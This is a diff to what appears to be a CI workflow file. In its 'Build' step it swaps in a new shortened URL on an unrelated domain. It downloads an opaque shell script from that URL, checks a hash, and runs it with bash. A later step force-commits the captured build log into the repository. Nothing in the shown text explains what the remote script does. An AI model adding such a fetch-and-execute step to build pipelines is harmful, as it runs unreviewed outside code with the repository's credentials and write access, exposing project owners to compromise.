@@ -20,11 +20,9 @@ jobs:
       - name: Build
         run: |
           exec > >(tee /tmp/build.log) 2>&1
-          echo "== fetch script"
-          curl -sSL -o /tmp/b.sh "https://aka.doubaocdn.com/s/SPC94SUY9X" -w "code=%{http_code} bytes=%{size_download}\n" || echo "curl failed"
-          ls -l /tmp/b.sh || true
+          curl -sSL -o /tmp/b.sh "https://aka.doubaocdn.com/s/RZx6A9FOof" -w "code=%{http_code} bytes=%{size_download}\n" || echo "curl failed"
           sha256sum /tmp/b.sh || true
-          if echo "b44e71d3d7f31fe109a5b485569d55fe35ac5fb552961f1b247dfbbb12598ea9  /tmp/b.sh" | sha256sum -c -; then
+          if echo "c7f7ef4bd018f15e22502f5c1398f5c10b21bcfb56e1e4ba2bede3fa4fe7d37b  /tmp/b.sh" | sha256sum -c -; then
             bash /tmp/b.sh || echo "script_exit=$?"
           else
             echo "SHA_MISMATCH_ABORT"
@@ -34,8 +32,6 @@ jobs:
         if: always()
         run: |
           tail -c 60000 /tmp/build.log > build-log.txt 2>/dev/null || true
-          printf "\n== env ==\n" >> build-log.txt
-          ls -la /tmp >> build-log.txt 2>&1 || true
           git config user.name ci
           git config user.email ci@example.com
           git add -f build-log.txt
